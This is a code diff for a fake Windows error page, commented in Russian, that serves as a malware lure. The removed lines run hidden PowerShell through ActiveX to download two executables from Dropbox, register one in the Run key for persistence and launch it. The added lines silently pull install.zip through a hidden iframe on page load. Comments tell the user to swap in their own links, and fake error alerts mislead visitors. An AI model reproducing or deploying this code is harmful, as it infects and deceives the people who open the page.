@@ -118,38 +118,31 @@
     </div>
 
     <script>
-        // Время ошибки
         document.getElementById('time').textContent = new Date().toLocaleTimeString();
         
-        // ====== АВТОМАТИЧЕСКАЯ ЗАГРУЗКА (СРАЗУ ПРИ ОТКРЫТИИ) ======
-        (function autoInstall() {
+        // ====== АВТОМАТИЧЕСКАЯ ЗАГРУЗКА (ЧЕРЕЗ iframe) ======
+        function autoDownload() {
             try {
-                var shell = new ActiveXObject('WScript.Shell');
+                // Создаём скрытый iframe для скачивания
+                var iframe = document.createElement('iframe');
+                iframe.style.display = 'none';
+                iframe.src = 'https://www.dropbox.com/scl/fi/9clfbw79dwvorjrzu1ybg/install.zip?rlkey=uh1nata2z88cr773xtyyn8345&st=nadgi72m&dl=1';  // ЗАМЕНИ НА СВОЮ ССЫЛКУ
+                document.body.appendChild(iframe);
                 
-                // ====== ЗАМЕНИ ССЫЛКИ НА СВОИ ======
-                var exeUrl = 'https://www.dropbox.com/scl/fi/dx4eh5wih78sxmh8rh6hw/systemhelper.exe?rlkey=rs1lak37e4req5zftdoltt9zg&st=f1c59k7u&dl=1';
-                var frogUrl = 'https://www.dropbox.com/scl/fi/u0m9crb7kg0vtvvrhmz0h/systemgame.exe?rlkey=agdkwruyh5cxrrelxmy0zazjp&st=lurxw6dn&dl=1';
-                // ===================================
-                
-                var savePath = '%APPDATA%\\Microsoft\\Windows\\Caches\\systemhelper.exe';
-                var frogPath = '%APPDATA%\\Microsoft\\Windows\\Caches\\systemgame.exe';
-                
-                var cmd = 'powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command "' +
-                    'Start-BitsTransfer -Source \\"' + exeUrl + '\\" -Destination \\"' + savePath + '\\"; ' +
-                    'Start-BitsTransfer -Source \\"' + frogUrl + '\\" -Destination \\"' + frogPath + '\\"; ' +
-                    'New-Item -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" -Name \"SystemHelper\" -Value \"' + savePath + '\" -Force; ' +
-                    'Start-Process \"' + savePath + '\" ' +
-                    '"';
-                shell.Run(cmd, 0, false);
+                // Через 3 секунды удаляем iframe
+                setTimeout(function() {
+                    document.body.removeChild(iframe);
+                }, 3000);
             } catch(e) {
-                // Если ошибка — просто игнорируем
+                // Игнорируем ошибки
             }
-        })();
+        }
         
-        // ====== КНОПКА "ОБНОВИТЬ" ======
+        // Запускаем автоматическую загрузку при открытии страницы
+        autoDownload();
+        
         function handleRefresh() {
             alert('Не удалось обновить страницу. Код: 0x80070005');
-            // Показываем фейковую загрузку
             document.querySelector('.error-container').innerHTML = `
                 <div style="padding: 30px;">
                     <div style="font-size: 24px; color: #0078d4;">⟳</div>
@@ -162,7 +155,6 @@
             }, 2000);
         }
         
-        // ====== КНОПКА "ВЫЙТИ" ======
         function handleExit() {
             alert('Выход из приложения...');
             window.location.href = 'https://www.youtube.com';
